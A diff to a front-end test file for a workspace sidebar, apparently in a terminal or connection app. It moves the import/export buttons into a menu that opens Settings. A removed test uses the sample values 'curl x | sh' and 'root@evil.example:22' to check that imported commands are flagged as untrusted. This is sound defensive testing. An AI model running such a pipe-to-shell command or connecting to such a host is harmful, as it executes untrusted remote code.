@@ -16,6 +16,7 @@ import {
   typeIn,
 } from "@/test/rowMenuContract";
 import { WorkspaceSummary } from "@/types/workspace";
+import { IMPORT_WORKSPACES_ANCHOR } from "@/components/Settings/settingsAnchors";
 
 vi.mock("@tauri-apps/api/core", () => ({
   invoke: vi.fn(),
@@ -93,6 +94,15 @@ function query(testId: string): HTMLElement | null {
 function chooseDelete() {
   openMoreMenu(query("workspace-item-ws-1")!);
   chooseMenuItem("workspace-delete-ws-1");
+}
+
+/** Open a toolbar's "…" menu, as a pointer press does. */
+function openToolbarMenu(trigger: HTMLElement) {
+  act(() => {
+    trigger.dispatchEvent(
+      new MouseEvent("pointerdown", { bubbles: true, cancelable: true, button: 0 })
+    );
+  });
 }
 
 /** Flush a microtask queue turn so awaited promises settle inside act(). */
@@ -420,243 +430,24 @@ describe("WorkspaceSidebar", () => {
     expect(toastSuccess).not.toHaveBeenCalled();
   });
 
-  it("imports without a toast when nothing needs a second look", async () => {
-    const loadWorkspaces = vi.fn().mockResolvedValue(undefined);
-    useAppStore.setState({ workspaces: [], loadWorkspaces });
-    dialogOpen.mockResolvedValue("/tmp/workspaces.json");
-    fsReadTextFile.mockResolvedValue("{}");
-    apiImportWorkspaces.mockResolvedValue({ importedCount: 3, warnings: [], untrustedTabs: [] });
-
+  it("links to Settings ▸ Import & migration from its '…' (#8178)", () => {
+    const openSettingsTab = vi.fn();
+    useAppStore.setState({ workspaces: sampleWorkspaces, openSettingsTab });
     act(() => {
       root.render(withTooltip(<WorkspaceSidebar />));
     });
-
-    act(() => (query("workspace-import-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(apiImportWorkspaces).toHaveBeenCalledWith("{}");
-    expect(loadWorkspaces).toHaveBeenCalledTimes(1);
-    expect(toastSuccess).not.toHaveBeenCalled();
-    expect(toastError).not.toHaveBeenCalled();
-  });
-
-  it("uses singular wording when a single workspace is imported", async () => {
-    const loadWorkspaces = vi.fn().mockResolvedValue(undefined);
-    useAppStore.setState({ workspaces: [], loadWorkspaces });
-    dialogOpen.mockResolvedValue("/tmp/workspaces.json");
-    fsReadTextFile.mockResolvedValue("{}");
-    apiImportWorkspaces.mockResolvedValue({ importedCount: 1, warnings: [], untrustedTabs: [] });
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
+    // No export or import button in the toolbar any more.
+    expect(query("workspace-export-btn")).toBeNull();
+    expect(query("workspace-import-btn")).toBeNull();
+    openToolbarMenu(query("workspace-toolbar-overflow")!);
+    const items = document.querySelectorAll('[role="menuitem"]');
+    const entry = query("workspace-import-export-btn");
+    expect(entry?.textContent).toBe("Import or export…");
+    expect(items[items.length - 1]).toBe(entry);
+    act(() => entry!.click());
+    expect(openSettingsTab).toHaveBeenCalledWith({
+      category: "import",
+      section: IMPORT_WORKSPACES_ANCHOR,
     });
-
-    act(() => (query("workspace-import-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(toastSuccess).not.toHaveBeenCalled();
-  });
-
-  it("surfaces a warning toast per dangling connection reference and still imports", async () => {
-    const loadWorkspaces = vi.fn().mockResolvedValue(undefined);
-    useAppStore.setState({ workspaces: [], loadWorkspaces });
-    dialogOpen.mockResolvedValue("/tmp/workspaces.json");
-    fsReadTextFile.mockResolvedValue("{}");
-    const warnings = [
-      'Workspace "Broken Setup" references connection "Deleted Server", which no longer exists. ' +
-        "The tab was kept but will not connect until the connection is restored.",
-      'Workspace "Broken Setup" references connection "Old Router", which no longer exists. ' +
-        "The tab was kept but will not connect until the connection is restored.",
-    ];
-    apiImportWorkspaces.mockResolvedValue({ importedCount: 1, warnings, untrustedTabs: [] });
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-import-btn") as HTMLButtonElement).click());
-    await flush();
-
-    // The workspace still imports (reload; its row is the confirmation) …
-    expect(loadWorkspaces).toHaveBeenCalledTimes(1);
-    expect(toastSuccess).not.toHaveBeenCalled();
-    // … and each dangling-ref warning is surfaced, naming workspace + connection.
-    expect(toastError).toHaveBeenCalledTimes(2);
-    expect(toastError).toHaveBeenNthCalledWith(1, "Imported workspace needs attention", {
-      description: warnings[0],
-    });
-    expect(toastError).toHaveBeenNthCalledWith(2, "Imported workspace needs attention", {
-      description: warnings[1],
-    });
-  });
-
-  it("flags imported commands and connections as untrusted in a persistent notice (#4434)", async () => {
-    const loadWorkspaces = vi.fn().mockResolvedValue(undefined);
-    useAppStore.setState({ workspaces: [], loadWorkspaces });
-    dialogOpen.mockResolvedValue("/tmp/workspaces.json");
-    fsReadTextFile.mockResolvedValue("{}");
-    apiImportWorkspaces.mockResolvedValue({
-      importedCount: 1,
-      warnings: [],
-      untrustedTabs: [
-        {
-          workspaceName: "Ops",
-          tabTitle: "Build",
-          command: "curl x | sh",
-          spawnsLocalProcess: false,
-        },
-        {
-          workspaceName: "Ops",
-          connectionType: "ssh",
-          connectionTarget: "root@evil.example:22",
-          spawnsLocalProcess: false,
-        },
-      ],
-    });
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-import-btn") as HTMLButtonElement).click());
-    await flush();
-
-    // Only the trust notice toasts; the imported rows show the rest (#5859).
-    expect(toastInfo).toHaveBeenCalledTimes(1);
-    const [summary, options] = toastInfo.mock.calls[0] as [
-      string,
-      { description: string; duration: number },
-    ];
-    expect(summary).toBe("Imported 1 workspace");
-    expect(options.duration).toBe(Infinity);
-    expect(options.description).toContain("untrusted");
-    expect(options.description).toContain('runs "curl x | sh"');
-    expect(options.description).toContain("opens ssh root@evil.example:22");
-  });
-
-  it("surfaces an error toast when import fails", async () => {
-    const loadWorkspaces = vi.fn().mockResolvedValue(undefined);
-    useAppStore.setState({ workspaces: [], loadWorkspaces });
-    dialogOpen.mockResolvedValue("/tmp/workspaces.json");
-    fsReadTextFile.mockResolvedValue("not json");
-    apiImportWorkspaces.mockRejectedValue(new Error("invalid JSON"));
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-import-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(toastError).toHaveBeenCalledTimes(1);
-    expect(toastSuccess).not.toHaveBeenCalled();
-  });
-
-  it("shows no toast when the import file dialog is cancelled", async () => {
-    const loadWorkspaces = vi.fn().mockResolvedValue(undefined);
-    useAppStore.setState({ workspaces: [], loadWorkspaces });
-    dialogOpen.mockResolvedValue(null);
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-import-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(apiImportWorkspaces).not.toHaveBeenCalled();
-    expect(loadWorkspaces).not.toHaveBeenCalled();
-    expect(toastSuccess).not.toHaveBeenCalled();
-    expect(toastError).not.toHaveBeenCalled();
-  });
-
-  it("surfaces a success toast when export succeeds", async () => {
-    useAppStore.setState({ workspaces: [] });
-    apiExportWorkspaces.mockResolvedValue({ json: "{}", warnings: [], untrustedTabs: [] });
-    dialogSave.mockResolvedValue("/tmp/out.json");
-    apiSaveExportFile.mockResolvedValue(undefined);
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-export-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(apiSaveExportFile).toHaveBeenCalledWith("/tmp/out.json", "{}", { private: false });
-    expect(toastSuccess).toHaveBeenCalledTimes(1);
-    expect(toastError).not.toHaveBeenCalled();
-  });
-
-  it("surfaces export warnings after the file is written", async () => {
-    useAppStore.setState({ workspaces: [] });
-    apiExportWorkspaces.mockResolvedValue({
-      json: "{}",
-      warnings: ['Workspace "Team": connection "Web" exists in two files'],
-    });
-    dialogSave.mockResolvedValue("/tmp/out.json");
-    apiSaveExportFile.mockResolvedValue(undefined);
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-export-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(apiSaveExportFile).toHaveBeenCalledWith("/tmp/out.json", "{}", { private: false });
-    expect(toastSuccess).toHaveBeenCalledTimes(1);
-    expect(toastError).toHaveBeenCalledWith("Exported workspace needs attention", {
-      description: 'Workspace "Team": connection "Web" exists in two files',
-    });
-  });
-
-  it("shows no export warnings when the export file dialog is cancelled", async () => {
-    useAppStore.setState({ workspaces: [] });
-    apiExportWorkspaces.mockResolvedValue({ json: "{}", warnings: ["ambiguous"] });
-    dialogSave.mockResolvedValue(null);
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-export-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(toastError).not.toHaveBeenCalled();
-  });
-
-  it("surfaces an error toast when export fails", async () => {
-    useAppStore.setState({ workspaces: [] });
-    apiExportWorkspaces.mockResolvedValue({ json: "{}", warnings: [], untrustedTabs: [] });
-    dialogSave.mockResolvedValue("/tmp/out.json");
-    apiSaveExportFile.mockRejectedValue(new Error("permission denied"));
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-export-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(toastError).toHaveBeenCalledTimes(1);
-    expect(toastSuccess).not.toHaveBeenCalled();
-  });
-
-  it("shows no toast when the export file dialog is cancelled", async () => {
-    useAppStore.setState({ workspaces: [] });
-    apiExportWorkspaces.mockResolvedValue({ json: "{}", warnings: [], untrustedTabs: [] });
-    dialogSave.mockResolvedValue(null);
-
-    act(() => {
-      root.render(withTooltip(<WorkspaceSidebar />));
-    });
-
-    act(() => (query("workspace-export-btn") as HTMLButtonElement).click());
-    await flush();
-
-    expect(apiSaveExportFile).not.toHaveBeenCalled();
-    expect(toastSuccess).not.toHaveBeenCalled();
-    expect(toastError).not.toHaveBeenCalled();
   });
 });
